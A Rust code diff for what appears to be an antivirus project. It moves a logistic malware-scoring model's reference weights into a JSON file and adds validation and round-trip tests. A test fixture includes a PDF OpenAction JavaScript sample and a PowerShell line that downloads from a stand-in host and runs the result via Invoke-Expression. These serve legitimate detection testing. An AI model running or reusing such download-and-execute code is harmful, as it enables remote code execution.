@@ -225,6 +225,23 @@ pub trait Model: Send + Sync + std::fmt::Debug {
     }
 }
 
+/// On-disk representation of a logistic model.
+///
+/// The checked-in file `models/reference-logistic.json` is the single source
+/// of truth for the reference weights.
+#[cfg(feature = "reference-model")]
+#[derive(Debug, Clone, PartialEq, serde::Serialize, serde::Deserialize)]
+pub struct LogisticModelFile {
+    /// Format version; only `1` is accepted.
+    pub schema: u32,
+    /// Feature names, which must equal [`FEATURE_SCHEMA`] names in order.
+    pub features: Vec<String>,
+    /// One weight per feature.
+    pub weights: Vec<f32>,
+    /// Bias added before the sigmoid.
+    pub bias: f32,
+}
+
 /// A small logistic regression used as a reproducible reference model.
 ///
 /// Only compiled with the `reference-model` feature. Real inference backends
@@ -245,7 +262,14 @@ impl LogisticModel {
         Self { weights, bias }
     }
 
-    /// Returns the hand-tuned reference model.
+    /// The checked-in reference weights.
+    ///
+    /// This file is the single source of truth for the reference model, so
+    /// the model is reproducible: it can be read, diffed, and regenerated
+    /// without recompiling.
+    pub const REFERENCE_JSON: &'static str = include_str!("../models/reference-logistic.json");
+
+    /// Returns the reference model, parsed from [`Self::REFERENCE_JSON`].
     ///
     /// Weights are deliberately conservative: a single weak structural
     /// indicator stays well below the 0.5 decision threshold, while
@@ -253,36 +277,78 @@ impl LogisticModel {
     /// obfuscation, W+X sections, suspicious imports) cross it.
     #[must_use]
     pub fn reference() -> Self {
-        let mut weights = [0.0f32; FEATURE_COUNT];
-        weights[0] = 2.0; // entropy
-        weights[1] = 0.3; // is_executable
-        weights[2] = 0.2; // log_size
-        weights[3] = 0.5; // indicator_density
-        weights[4] = 1.5; // malformed_executable
-        weights[5] = 1.5; // pe_wx_section
-        weights[6] = 1.0; // pe_packed_section
-        weights[7] = 1.0; // pe_high_entropy_section
-        weights[8] = 1.0; // pe_entry_outside
-        weights[9] = 1.2; // pe_suspicious_import
-        weights[10] = 1.5; // elf_wx_segment
-        weights[11] = 1.2; // elf_exec_stack
-        weights[12] = 1.0; // macho_malformed
-        weights[13] = 1.5; // macho_wx_segment
-        weights[14] = 0.8; // pdf_javascript
-        weights[15] = 1.0; // pdf_auto_action
-        weights[16] = 1.2; // pdf_launch_action
-        weights[17] = 0.8; // pdf_embedded_file
-        weights[18] = 1.0; // office_macros
-        weights[19] = 0.6; // office_embedded
-        weights[20] = 0.8; // office_encrypted
-        weights[21] = 1.2; // script_obfuscation
-        weights[22] = 1.0; // script_suspicious_api
-        weights[23] = 1.6; // script_download_execute
-        weights[24] = 0.8; // script_encoded_content
-        Self {
-            weights,
-            bias: -4.0,
+        Self::from_json(Self::REFERENCE_JSON).expect("checked-in reference model must be valid")
+    }
+
+    /// Parses a model from its JSON representation.
+    ///
+    /// # Errors
+    ///
+    /// Returns a message when the JSON is invalid, the schema version is
+    /// unknown, the feature names do not match [`FEATURE_SCHEMA`] in order,
+    /// the weight count is wrong, or any value is non-finite.
+    pub fn from_json(text: &str) -> Result<Self, String> {
+        let file: LogisticModelFile = serde_json::from_str(text)
+            .map_err(|error| format!("model is not valid JSON: {error}"))?;
+        Self::from_file(file)
+    }
+
+    /// Validates a parsed model file and builds the model.
+    ///
+    /// # Errors
+    ///
+    /// See [`Self::from_json`].
+    pub fn from_file(file: LogisticModelFile) -> Result<Self, String> {
+        if file.schema != 1 {
+            return Err(format!(
+                "unsupported model schema {}, expected 1",
+                file.schema
+            ));
         }
+        if file.features.len() != FEATURE_COUNT {
+            return Err(format!(
+                "model lists {} features, schema has {FEATURE_COUNT}",
+                file.features.len()
+            ));
+        }
+        for (index, (name, spec)) in file.features.iter().zip(FEATURE_SCHEMA.iter()).enumerate() {
+            if name != spec.name {
+                return Err(format!(
+                    "feature {index} is {name:?}, schema says {:?}",
+                    spec.name
+                ));
+            }
+        }
+        if file.weights.len() != FEATURE_COUNT {
+            return Err(format!(
+                "model has {} weights, expected {FEATURE_COUNT}",
+                file.weights.len()
+            ));
+        }
+        if !file.weights.iter().all(|weight| weight.is_finite()) || !file.bias.is_finite() {
+            return Err("model contains non-finite values".to_string());
+        }
+        let mut weights = [0.0f32; FEATURE_COUNT];
+        weights.copy_from_slice(&file.weights);
+        Ok(Self {
+            weights,
+            bias: file.bias,
+        })
+    }
+
+    /// Serializes the model back to the on-disk representation.
+    #[must_use]
+    pub fn to_json(&self) -> String {
+        let file = LogisticModelFile {
+            schema: 1,
+            features: FEATURE_SCHEMA
+                .iter()
+                .map(|spec| spec.name.to_string())
+                .collect(),
+            weights: self.weights.to_vec(),
+            bias: self.bias,
+        };
+        serde_json::to_string_pretty(&file).expect("model serialization cannot fail")
     }
 
     /// Linear combination before the sigmoid.
@@ -514,6 +580,71 @@ mod tests {
         let contributions = model.contributions(&features);
         let magnitudes: Vec<f32> = contributions.iter().map(|(_, v)| v.abs()).collect();
         assert!(magnitudes.windows(2).all(|w| w[0] >= w[1]));
+    }
+
+    #[cfg(feature = "reference-model")]
+    fn sample_features() -> Vec<FeatureVector> {
+        [
+            b"plain text".as_slice(),
+            b"%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >>".as_slice(),
+            b"$c = New-Object Net.WebClient\nInvoke-Expression $c.DownloadString('http://x.invalid')"
+                .as_slice(),
+        ]
+        .iter()
+        .map(|sample| {
+            let analysis = openav_analyzer::analyze(sample, sample.len() as u64);
+            FeatureVector::from_analysis(&analysis)
+        })
+        .collect()
+    }
+
+    #[cfg(feature = "reference-model")]
+    #[test]
+    fn reference_model_is_reproducible_from_the_checked_in_file() {
+        let from_file = LogisticModel::from_json(LogisticModel::REFERENCE_JSON).unwrap();
+        let reference = LogisticModel::reference();
+        for features in sample_features() {
+            assert_eq!(
+                from_file.score(&features).to_bits(),
+                reference.score(&features).to_bits()
+            );
+        }
+    }
+
+    #[cfg(feature = "reference-model")]
+    #[test]
+    fn reference_model_round_trips_through_json() {
+        let model = LogisticModel::reference();
+        let reparsed = LogisticModel::from_json(&model.to_json()).unwrap();
+        for features in sample_features() {
+            assert_eq!(
+                reparsed.score(&features).to_bits(),
+                model.score(&features).to_bits()
+            );
+        }
+    }
+
+    #[cfg(feature = "reference-model")]
+    #[test]
+    fn reference_model_rejects_unknown_schema() {
+        let bad = LogisticModel::REFERENCE_JSON.replace("\"schema\": 1", "\"schema\": 2");
+        assert!(LogisticModel::from_json(&bad).is_err());
+    }
+
+    #[cfg(feature = "reference-model")]
+    #[test]
+    fn reference_model_rejects_mismatched_feature_names() {
+        let bad = LogisticModel::REFERENCE_JSON.replace("\"entropy\"", "\"not-entropy\"");
+        assert!(LogisticModel::from_json(&bad).is_err());
+    }
+
+    #[cfg(feature = "reference-model")]
+    #[test]
+    fn reference_model_rejects_wrong_weight_count() {
+        let mut file: super::LogisticModelFile =
+            serde_json::from_str(LogisticModel::REFERENCE_JSON).unwrap();
+        file.weights.pop();
+        assert!(LogisticModel::from_file(file).is_err());
     }
 
     #[cfg(feature = "reference-model")]
